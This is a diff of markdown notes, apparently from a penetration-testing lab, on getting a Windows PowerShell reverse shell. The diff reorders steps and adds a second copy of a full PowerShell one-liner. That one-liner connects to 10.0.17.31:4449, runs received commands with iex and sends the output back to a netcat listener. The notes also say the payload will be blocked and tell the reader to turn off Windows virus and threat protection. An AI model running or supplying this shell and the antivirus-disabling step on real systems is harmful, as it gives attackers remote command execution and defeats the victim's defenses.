@@ -129,12 +129,18 @@ nc -nlvp 4449
 * Windows Powershell Reverse Shell
 
 
-* turn off windows virus and threat protection
-
-<img width="863" height="625" alt="image" src="https://github.com/user-attachments/assets/9025d3a2-7903-402b-a1b3-595a0f056faf" />
-
 * in the windows command prompt
 
 ```
 powershell -c "$client = New-Object System.Net.Sockets.TCPClient(‘10.0.17.31’,4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
+ * it will be blocked
+
+* turn off windows virus and threat protection
+
+<img width="863" height="625" alt="image" src="https://github.com/user-attachments/assets/9025d3a2-7903-402b-a1b3-595a0f056faf" />
+
+
+```
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.31',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
